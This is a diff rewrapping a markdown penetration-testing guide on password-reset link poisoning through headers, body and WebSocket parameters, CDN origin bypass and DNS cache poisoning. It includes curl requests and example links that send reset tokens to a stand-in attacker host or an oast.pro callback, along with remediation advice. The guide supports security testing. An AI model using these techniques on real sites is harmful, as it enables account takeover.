@@ -2,7 +2,10 @@
 
 ## Overview
 
-Attacker manipulates reset/magic link generation → token sent to attacker-controlled destination. Root cause: server trusts client-supplied inputs (headers, body params, WebSocket fields, DNS) when constructing reset URL.
+Attacker manipulates reset/magic link generation → token sent to
+attacker-controlled destination. Root cause: server trusts client-supplied
+inputs (headers, body params, WebSocket fields, DNS) when constructing reset
+URL.
 
 Eight vectors:
 
@@ -22,11 +25,14 @@ Eight vectors:
 ## Indicators of Vulnerability
 
 - Password reset email link domain matches `Host` header sent in request
-- App reflects `X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, or `Forwarded` in outgoing email links
+- App reflects `X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, or
+  `Forwarded` in outgoing email links
 - `Referer` value appears as base URL in reset email link
-- Reset body contains URL param (`resetPasswordUrl`, `callback_url`, `redirect_uri`, `return_url`, `next`) controlling link destination
+- Reset body contains URL param (`resetPasswordUrl`, `callback_url`,
+  `redirect_uri`, `return_url`, `next`) controlling link destination
 - Passwordless login passes URL through WebSocket or API params
-- Auth/SSO endpoint appends session tokens to client-controlled redirect destination
+- Auth/SSO endpoint appends session tokens to client-controlled redirect
+  destination
 - DNS resolver shows low source port entropy or accepts fragmented IP responses
 - CDN response headers (`X-Cache`, `Via`, `Server: Akamai`)
 
@@ -71,7 +77,8 @@ curl -s -X POST https://target.example.com/forgot-password \
   -d "email=your-test@example.com"
 ```
 
-**Tooling:** Use `http://UNIQUE-ID.oast.pro/` as callback URL. When victim clicks poisoned link, token appears in oast.pro interaction log.
+**Tooling:** Use `http://UNIQUE-ID.oast.pro/` as callback URL. When victim
+clicks poisoned link, token appears in oast.pro interaction log.
 
 ---
 
@@ -126,7 +133,9 @@ email=victim@target.example.com
 curl "https://target.example.com/reset?token=abc123secret"
 ```
 
-**Recon tip:** Use Caido Match and Replace injecting Referer pointing to `http://UNIQUE-ID.oast.pro/` across all reset requests. Passively catches Referer-based poisoning alongside Host-based variants.
+**Recon tip:** Use Caido Match and Replace injecting Referer pointing to
+`http://UNIQUE-ID.oast.pro/` across all reset requests. Passively catches
+Referer-based poisoning alongside Host-based variants.
 
 ---
 
@@ -183,7 +192,8 @@ Modified:
 
 Victim receives: `https://attacker.example.com?quickLogin=XXXXXXXXXXXXXXXXXXXX`
 
-Use captured token on legitimate endpoint: `https://target.example.com/login?quickLogin=XXXXXXXXXXXXXXXXXXXX`
+Use captured token on legitimate endpoint:
+`https://target.example.com/login?quickLogin=XXXXXXXXXXXXXXXXXXXX`
 
 ```bash
 # Enable WebSocket interception in Caido
@@ -259,7 +269,8 @@ curl -k -X POST "https://ORIGIN_IP/forgot-password" \
   -d "email=victim@target.example.com"
 ```
 
-Victim receives: `https://www.target.example.com.attacker.example.com/reset?token=SECRET_TOKEN`
+Victim receives:
+`https://www.target.example.com.attacker.example.com/reset?token=SECRET_TOKEN`
 
 ```bash
 curl -k -X POST "https://target.example.com/reset-password" \
@@ -277,10 +288,13 @@ curl -sI https://target.example.com | grep -i server
 
 ## Variant 8: DNS Cache Poisoning of Email Delivery
 
-App resolves recipient email domain via DNS to find MX. Vulnerable resolver → injected MX record → all reset emails intercepted.
+App resolves recipient email domain via DNS to find MX. Vulnerable resolver →
+injected MX record → all reset emails intercepted.
 
-**Kaminsky attack requirements:** predictable DNS source ports/transaction IDs; no DNSSEC; ability to trigger queries to target mail domain.
-**IP fragmentation requirements:** resolver accepts fragmented IP responses (large EDNS buffer); no DNSSEC.
+**Kaminsky attack requirements:** predictable DNS source ports/transaction IDs;
+no DNSSEC; ability to trigger queries to target mail domain.
+**IP fragmentation requirements:** resolver accepts fragmented IP responses
+(large EDNS buffer); no DNSSEC.
 
 ### Step 1: Identify resolver properties
 
@@ -288,7 +302,8 @@ App resolves recipient email domain via DNS to find MX. Vulnerable resolver → 
 test@0100000001.analysis.attacker.example.com
 ```
 
-Observe source port distribution, DNSSEC, DNS cookies, fragmentation acceptance, EDNS buffer size.
+Observe source port distribution, DNSSEC, DNS cookies, fragmentation acceptance,
+EDNS buffer size.
 
 ```bash
 # DNS Reset Checker tool:
@@ -318,7 +333,8 @@ OWASP password reset compliance: ~19/146 (13%)
 
 **Key notes:**
 
-- Attacker doesn't need to compromise victim's email — DNS poisoning redirects app's outgoing SMTP at network level
+- Attacker doesn't need to compromise victim's email — DNS poisoning redirects
+  app's outgoing SMTP at network level
 - NAT/PAT can de-randomize UDP source ports even if resolver randomizes
 - TLS for email only helps if certificates properly validated
 
@@ -346,12 +362,21 @@ curl -s -X POST https://target.example.com/forgot-password \
 
 ## Key Takeaways
 
-1. **Root cause always same**: server constructs link using client-supplied value without server-side allowlist or hardcoded base URL.
-2. **Fix**: never derive reset URL base from client input. Hardcode `BASE_URL`. If multi-tenancy requires dynamic URLs, use strict server-side allowlist.
-3. **Test all header vectors**: `Host`, `X-Forwarded-Host`, `X-Host`, `X-Forwarded-Server`, `Forwarded`, `Referer`, `Origin` on every reset/magic-link endpoint.
-4. **CDN presence doesn't prevent attack**: origin IP discoverable via subdomain enumeration or historical DNS.
-5. **Regex validation requires end anchors**: pattern without `$` passes for any string starting with expected prefix.
+1. **Root cause always same**: server constructs link using client-supplied
+   value without server-side allowlist or hardcoded base URL.
+2. **Fix**: never derive reset URL base from client input. Hardcode `BASE_URL`.
+   If multi-tenancy requires dynamic URLs, use strict server-side allowlist.
+3. **Test all header vectors**: `Host`, `X-Forwarded-Host`, `X-Host`,
+   `X-Forwarded-Server`, `Forwarded`, `Referer`, `Origin` on every
+   reset/magic-link endpoint.
+4. **CDN presence doesn't prevent attack**: origin IP discoverable via subdomain
+   enumeration or historical DNS.
+5. **Regex validation requires end anchors**: pattern without `$` passes for any
+   string starting with expected prefix.
 6. **Client-supplied body/WebSocket params as dangerous as headers**.
 7. **DNS is overlooked vector**: IP fragmentation affects 42.5% of tested apps.
-8. **Token-in-URL compounds open redirect impact**: non-validated redirect param + token appended = 1-click ATO.
-9. **Always check oast.pro for passive discovery**: Caido Match and Replace injecting attacker headers/Referer across all traffic reveals poisoning vectors.
+8. **Token-in-URL compounds open redirect impact**: non-validated redirect param
+   + token appended = 1-click ATO.
+9. **Always check oast.pro for passive discovery**: Caido Match and Replace
+   injecting attacker headers/Referer across all traffic reveals poisoning
+   vectors.
